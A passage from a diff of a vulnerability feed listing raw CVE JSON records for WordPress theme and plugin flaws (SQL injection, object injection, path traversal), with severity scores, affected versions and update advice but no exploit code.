"21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-152407", "datePublished": "2026-12-19T18:14:05.248Z", "dateReserved": "2026-12-15T11:38:18.000Z", "dateUpdated": "2026-12-21T11:11:54.042Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-152407", "date": "2026-12-21", "epss": "0.0051", "percentile": "0.4501" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "collectionURL": "https://themeforest.net", "defaultStatus": "unaffected", "packageName": "xstore", "product": "XStore", "vendor": "8theme.com", "versions": [ { "changes": [ { "at": "9.7.12", "status": "unaffected" } ], "lessThan": "9.7.12", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "source": "audit@patchstack.com" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in 8theme.com XStore xstore allows Blind SQL Injection.This issue affects XStore: from n/a before 9.7.12." } ], "id": "CVE-2026-152407", "lastModified": "2026-12-21T09:47:39.823", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "LOW", "baseScore": 9.3, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:L", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 4.7, "source": "audit@patchstack.com", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2026-152407", "options": [ { "exploitation": "none" }, { "automatable": "yes" }, { "technicalImpact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-20T16:21:02.947316Z", "version": "2.0.3" } } ] }, "published": "2026-12-20T21:13:57.477", "references": [ { "source": "audit@patchstack.com", "url": "https://patchstack.com/database/wordpress/theme/xstore/vulnerability/wordpress-xstore-theme-9-7-12-sql-injection-vulnerability?_s_id=cve" } ], "sourceIdentifier": "audit@patchstack.com", "vulnStatus": "Deferred", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-89" } ], "source": "audit@patchstack.com", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-152407", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-20T16:21:02.947316Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-20T16:29:20.930Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://themeforest.net", "defaultStatus": "unaffected", "packageName": "xstore", "product": "XStore", "vendor": "8theme.com", "versions": [ { "changes": [ { "at": "9.7.12", "status": "unaffected" } ], "lessThan": "9.7.12", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "daroo | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-17T17:36:58.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in 8theme.com XStore xstore allows Blind SQL Injection.\u003cp\u003eThis issue affects XStore: from n/a before 9.7.12.\u003c/p\u003e" } ], "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in 8theme.com XStore xstore allows Blind SQL Injection.This issue affects XStore: from n/a before 9.7.12." } ], "impacts": [ { "capecId": "CAPEC-7", "descriptions": [ { "lang": "en", "value": "Blind SQL Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "LOW", "baseScore": 9.3, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:N/A:L", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-19T18:14:05.248Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/theme/xstore/vulnerability/wordpress-xstore-theme-9-7-12-sql-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress XStore theme to the latest available version (at least 9.7.12)." } ], "value": "Update the WordPress XStore theme to the latest available version (at least 9.7.12)." } ], "title": "WordPress XStore theme \u003c 9.7.12 - SQL Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-152407", "datePublished": "2026-12-19T18:14:05.248Z", "dateReserved": "2026-12-15T11:38:18.000Z", "dateUpdated": "2026-12-20T16:35:12.594Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2" } } }
 
-### [(Previdian) CVE-2026-135997 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2026-135997)
+### [(Previdian) CVE-2026-141032 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2026-141032)
 2026-12-21 · CIRCL KEV (exploited CVEs)
 Evidence: first-party · single source · full text
 
-> " } ), "tags": ( "x_known-exploited-vulnerability", "x_open-source" ), "title": "WordPress Enable Media Replace plugin \u003c 5
+> " } ), "tags": ( "x_known-exploited-vulnerability", "x_open-source" ), "title": "WordPress Product Filter by WBW plugin \u003c 4
 
-{ "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-135997", "options": [ { "Exploitation": "none" }, { "Automatable": "no" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T15:40:32.127720Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-05T15:48:28.868Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "enable-media-replace", "product": "Enable Media Replace", "vendor": "ShortPixel", "versions": [ { "changes": [ { "at": "5.0.0", "status": "unaffected" } ], "lessThan": "5.0.0", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "Kang MinSeok (AhnLab) | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-03T13:09:09.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Deserialization of Untrusted Data vulnerability in ShortPixel Enable Media Replace enable-media-replace allows Object Injection.\u003cp\u003eThis issue affects Enable Media Replace: from n/a before 5.0.0.\u003c/p\u003e" } ], "value": "Deserialization of Untrusted Data vulnerability in ShortPixel Enable Media Replace enable-media-replace allows Object Injection.This issue affects Enable Media Replace: from n/a before 5.0.0." } ], "impacts": [ { "capecId": "CAPEC-586", "descriptions": [ { "lang": "en", "value": "Object Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 8.8, "baseSeverity": "HIGH", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "LOW", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-502", "description": "Deserialization of Untrusted Data", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:08:26.406Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/enable-media-replace/vulnerability/wordpress-enable-media-replace-plugin-5-0-0-php-object-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress Enable Media Replace plugin to the latest available version (at least 5.0.0)." } ], "value": "Update the WordPress Enable Media Replace plugin to the latest available version (at least 5.0.0)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress Enable Media Replace plugin \u003c 5.0.0 - PHP Object Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-135997", "datePublished": "2026-12-05T14:00:24.686Z", "dateReserved": "2026-11-24T12:11:36.278Z", "dateUpdated": "2026-12-21T11:08:26.406Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-135997", "date": "2026-12-21", "epss": "0.00659", "percentile": "0.5319" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "enable-media-replace", "product": "Enable Media Replace", "vendor": "ShortPixel", "versions": [ { "changes": [ { "at": "5.0.0", "status": "unaffected" } ], "lessThan": "5.0.0", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "source": "audit@patchstack.com" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "Deserialization of Untrusted Data vulnerability in ShortPixel Enable Media Replace enable-media-replace allows Object Injection.This issue affects Enable Media Replace: from n/a before 5.0.0." } ], "id": "CVE-2026-135997", "lastModified": "2026-12-05T16:18:08.703", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 8.8, "baseSeverity": "HIGH", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "LOW", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "exploitabilityScore": 2.8, "impactScore": 5.9, "source": "audit@patchstack.com", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2026-135997", "options": [ { "exploitation": "none" }, { "automatable": "no" }, { "technicalImpact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T15:40:32.127720Z", "version": "2.0.3" } } ] }, "published": "2026-12-05T14:17:11.367", "references": [ { "source": "audit@patchstack.com", "url": "https://patchstack.com/database/wordpress/plugin/enable-media-replace/vulnerability/wordpress-enable-media-replace-plugin-5-0-0-php-object-injection-vulnerability?_s_id=cve" } ], "sourceIdentifier": "audit@patchstack.com", "vulnStatus": "Deferred", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-502" } ], "source": "audit@patchstack.com", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-135997", "options": [ { "Exploitation": "none" }, { "Automatable": "no" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T15:40:32.127720Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-05T15:46:38.631Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "enable-media-replace", "product": "Enable Media Replace", "vendor": "ShortPixel", "versions": [ { "changes": [ { "at": "5.0.0", "status": "unaffected" } ], "lessThan": "5.0.0", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "Kang MinSeok (AhnLab) | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-03T13:09:09.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Deserialization of Untrusted Data vulnerability in ShortPixel Enable Media Replace enable-media-replace allows Object Injection.\u003cp\u003eThis issue affects Enable Media Replace: from n/a before 5.0.0.\u003c/p\u003e" } ], "value": "Deserialization of Untrusted Data vulnerability in ShortPixel Enable Media Replace enable-media-replace allows Object Injection.This issue affects Enable Media Replace: from n/a before 5.0.0." } ], "impacts": [ { "capecId": "CAPEC-586", "descriptions": [ { "lang": "en", "value": "Object Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 8.8, "baseSeverity": "HIGH", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "LOW", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-502", "description": "Deserialization of Untrusted Data", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:08:26.406Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/enable-media-replace/vulnerability/wordpress-enable-media-replace-plugin-5-0-0-php-object-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress Enable Media Replace plugin to the latest available version (at least 5.0.0)." } ], "value": "Update the WordPress Enable Media Replace plugin to the latest available version (at least 5.0.0)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress Enable Media Replace plugin \u003c 5.0.0 - PHP Object Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-135997", "datePublished": "2026-12-05T14:00:24.686Z", "dateReserved": "2026-11-24T12:11:36.278Z", "dateUpdated": "2026-12-21T11:08:26.406Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2" } } }
+{ "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-141032", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T14:06:04.474594Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-05T15:16:40.391Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "woo-product-filter", "product": "Product Filter by WBW", "vendor": "WPFactory", "versions": [ { "changes": [ { "at": "4.0.2", "status": "unaffected" } ], "lessThan": "4.0.2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "nh4tvd | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-03T11:56:01.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.\u003cp\u003eThis issue affects Product Filter by WBW: from n/a before 4.0.2.\u003c/p\u003e" } ], "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.This issue affects Product Filter by WBW: from n/a before 4.0.2." } ], "impacts": [ { "capecId": "CAPEC-7", "descriptions": [ { "lang": "en", "value": "Blind SQL Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "NONE", "baseScore": 5.8, "baseSeverity": "MEDIUM", "confidentialityImpact": "LOW", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:06:46.631Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/woo-product-filter/vulnerability/wordpress-product-filter-by-wbw-plugin-4-0-2-sql-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress Product Filter by WBW plugin \u003c 4.0.2 - SQL Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-141032", "datePublished": "2026-12-05T12:09:27.627Z", "dateReserved": "2026-12-01T09:17:16.688Z", "dateUpdated": "2026-12-21T11:06:46.631Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-141032", "date": "2026-12-21", "epss": "0.00467", "percentile": "0.42011" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "woo-product-filter", "product": "Product Filter by WBW", "vendor": "WPFactory", "versions": [ { "changes": [ { "at": "4.0.2", "status": "unaffected" } ], "lessThan": "4.0.2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "source": "audit@patchstack.com" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.This issue affects Product Filter by WBW: from n/a before 4.0.2." } ], "id": "CVE-2026-141032", "lastModified": "2026-12-05T16:18:23.080", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "NONE", "baseScore": 5.8, "baseSeverity": "MEDIUM", "confidentialityImpact": "LOW", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N", "version": "3.1" }, "exploitabilityScore": 3.9, "impactScore": 1.4, "source": "audit@patchstack.com", "type": "Secondary" } ], "ssvcV203": [ { "source": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "ssvcData": { "id": "CVE-2026-141032", "options": [ { "exploitation": "none" }, { "automatable": "yes" }, { "technicalImpact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T14:06:04.474594Z", "version": "2.0.3" } } ] }, "published": "2026-12-05T13:18:19.947", "references": [ { "source": "audit@patchstack.com", "url": "https://patchstack.com/database/wordpress/plugin/woo-product-filter/vulnerability/wordpress-product-filter-by-wbw-plugin-4-0-2-sql-injection-vulnerability?_s_id=cve" } ], "sourceIdentifier": "audit@patchstack.com", "vulnStatus": "Deferred", "weaknesses": [ { "description": [ { "lang": "en", "value": "CWE-89" } ], "source": "audit@patchstack.com", "type": "Secondary" } ] } }, "vulnrichment": { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-141032", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "partial" } ], "role": "CISA Coordinator", "timestamp": "2026-12-05T14:06:04.474594Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-12-05T15:12:05.852Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "woo-product-filter", "product": "Product Filter by WBW", "vendor": "WPFactory", "versions": [ { "changes": [ { "at": "4.0.2", "status": "unaffected" } ], "lessThan": "4.0.2", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "nh4tvd | Patchstack Bug Bounty Program" } ], "datePublic": "2026-12-03T11:56:01.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.\u003cp\u003eThis issue affects Product Filter by WBW: from n/a before 4.0.2.\u003c/p\u003e" } ], "value": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027) vulnerability in WPFactory Product Filter by WBW woo-product-filter allows Blind SQL Injection.This issue affects Product Filter by WBW: from n/a before 4.0.2." } ], "impacts": [ { "capecId": "CAPEC-7", "descriptions": [ { "lang": "en", "value": "Blind SQL Injection" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "NONE", "baseScore": 5.8, "baseSeverity": "MEDIUM", "confidentialityImpact": "LOW", "integrityImpact": "NONE", "privilegesRequired": "NONE", "scope": "CHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:N/A:N", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-89", "description": "Improper Neutralization of Special Elements used in an SQL Command (\u0027SQL Injection\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:06:46.631Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/woo-product-filter/vulnerability/wordpress-product-filter-by-wbw-plugin-4-0-2-sql-injection-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "value": "Update the WordPress Product Filter by WBW plugin to the latest available version (at least 4.0.2)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress Product Filter by WBW plugin \u003c 4.0.2 - SQL Injection vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-141032", "datePublished": "2026-12-05T12:09:27.627Z", "dateReserved": "2026-12-01T09:17:16.688Z", "dateUpdated": "2026-12-21T11:06:46.631Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2" } } }
 
 ### [(Previdian) CVE-2026-105892 - Confirmed Exploitation](https://vulnerability.circl.lu/vuln/CVE-2026-105892)
 2026-12-21 · CIRCL KEV (exploited CVEs)
@@ -1406,6 +1660,14 @@ Evidence: first-party · single source · full text
 > " } ), "tags": ( "x_known-exploited-vulnerability", "x_open-source" ), "title": "WordPress rtMedia for WordPress, BuddyPress and bbPress plugin \u003c= 4
 
 { "containers": { "adp": [ { "metrics": [ { "other": { "content": { "id": "CVE-2026-105892", "options": [ { "Exploitation": "none" }, { "Automatable": "yes" }, { "Technical Impact": "total" } ], "role": "CISA Coordinator", "timestamp": "2026-10-11T12:05:29.841406Z", "version": "2.0.3" }, "type": "ssvc" } } ], "providerMetadata": { "dateUpdated": "2026-10-11T12:13:42.710Z", "orgId": "134c704f-9b21-4f2e-91b3-4a467353bcc0", "shortName": "CISA-ADP" }, "title": "CISA ADP Vulnrichment" } ], "cna": { "affected": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "buddypress-media", "product": "rtMedia for WordPress, BuddyPress and bbPress", "vendor": "rtCamp Inc.", "versions": [ { "changes": [ { "at": "4.7.14", "status": "unaffected" } ], "lessThanOrEqual": "4.7.13", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "credits": [ { "lang": "en", "type": "finder", "value": "Dthangws | Patchstack Bug Bounty Program" } ], "datePublic": "2026-10-08T17:28:43.000Z", "descriptions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Improper Limitation of a Pathname to a Restricted Directory (\u0027Path Traversal\u0027) vulnerability in rtCamp Inc. rtMedia for WordPress, BuddyPress and bbPress buddypress-media allows Path Traversal.\u003cp\u003eThis issue affects rtMedia for WordPress, BuddyPress and bbPress: from n/a through 4.7.13.\u003c/p\u003e" } ], "value": "Improper Limitation of a Pathname to a Restricted Directory (\u0027Path Traversal\u0027) vulnerability in rtCamp Inc. rtMedia for WordPress, BuddyPress and bbPress buddypress-media allows Path Traversal.This issue affects rtMedia for WordPress, BuddyPress and bbPress: from n/a through 4.7.13." } ], "impacts": [ { "capecId": "CAPEC-126", "descriptions": [ { "lang": "en", "value": "Path Traversal" } ] } ], "metrics": [ { "cvssV3_1": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": "HIGH", "privilegesRequired": "NONE", "scope": "UNCHANGED", "userInteraction": "NONE", "vectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H", "version": "3.1" }, "format": "CVSS", "scenarios": [ { "lang": "en", "value": "GENERAL" } ] } ], "problemTypes": [ { "descriptions": [ { "cweId": "CWE-22", "description": "Improper Limitation of a Pathname to a Restricted Directory (\u0027Path Traversal\u0027)", "lang": "en", "type": "CWE" } ] } ], "providerMetadata": { "dateUpdated": "2026-12-21T11:10:06.017Z", "orgId": "21595511-bba5-4825-b968-b78d1f9984a3", "shortName": "Patchstack" }, "references": [ { "tags": [ "vdb-entry" ], "url": "https://patchstack.com/database/wordpress/plugin/buddypress-media/vulnerability/wordpress-rtmedia-for-wordpress-buddypress-and-bbpress-plugin-4-7-13-arbitrary-file-deletion-vulnerability?_s_id=cve" } ], "solutions": [ { "lang": "en", "supportingMedia": [ { "base64": false, "type": "text/html", "value": "Update the WordPress rtMedia for WordPress, BuddyPress and bbPress plugin to the latest available version (at least 4.7.14)." } ], "value": "Update the WordPress rtMedia for WordPress, BuddyPress and bbPress plugin to the latest available version (at least 4.7.14)." } ], "tags": [ "x_known-exploited-vulnerability", "x_open-source" ], "title": "WordPress rtMedia for WordPress, BuddyPress and bbPress plugin \u003c= 4.7.13 - Arbitrary File Deletion vulnerability" } }, "cveMetadata": { "assignerOrgId": "21595511-bba5-4825-b968-b78d1f9984a3", "assignerShortName": "Patchstack", "cveId": "CVE-2026-105892", "datePublished": "2026-10-10T18:09:05.758Z", "dateReserved": "2026-10-06T00:18:26.658Z", "dateUpdated": "2026-12-21T11:10:06.017Z", "state": "PUBLISHED" }, "dataType": "CVE_RECORD", "dataVersion": "5.2", "vulnerability-lookup:meta": { "epss": { "cve": "CVE-2026-105892", "date": "2026-12-21", "epss": "0.0041", "percentile": "0.37092" }, "nvd": { "cve": { "affected": [ { "affectedData": [ { "collectionURL": "https://wordpress.org/plugins", "defaultStatus": "unaffected", "packageName": "buddypress-media", "product": "rtMedia for WordPress, BuddyPress and bbPress", "vendor": "rtCamp Inc.", "versions": [ { "changes": [ { "at": "4.7.14", "status": "unaffected" } ], "lessThanOrEqual": "4.7.13", "status": "affected", "version": "0", "versionType": "custom" } ] } ], "source": "audit@patchstack.com" } ], "cveTags": [], "descriptions": [ { "lang": "en", "value": "Improper Limitation of a Pathname to a Restricted Directory (\u0027Path Traversal\u0027) vulnerability in rtCamp Inc. rtMedia for WordPress, BuddyPress and bbPress buddypress-media allows Path Traversal.This issue affects rtMedia for WordPress, BuddyPress and bbPress: from n/a through 4.7.13." } ], "id": "CVE-2026-105892", "lastModified": "2026-10-13T13:28:15.717", "metrics": { "cvssMetricV31": [ { "cvssData": { "attackComplexity": "LOW", "attackVector": "NETWORK", "availabilityImpact": "HIGH", "baseScore": 9.8, "baseSeverity": "CRITICAL", "confidentialityImpact": "HIGH", "integrityImpact": 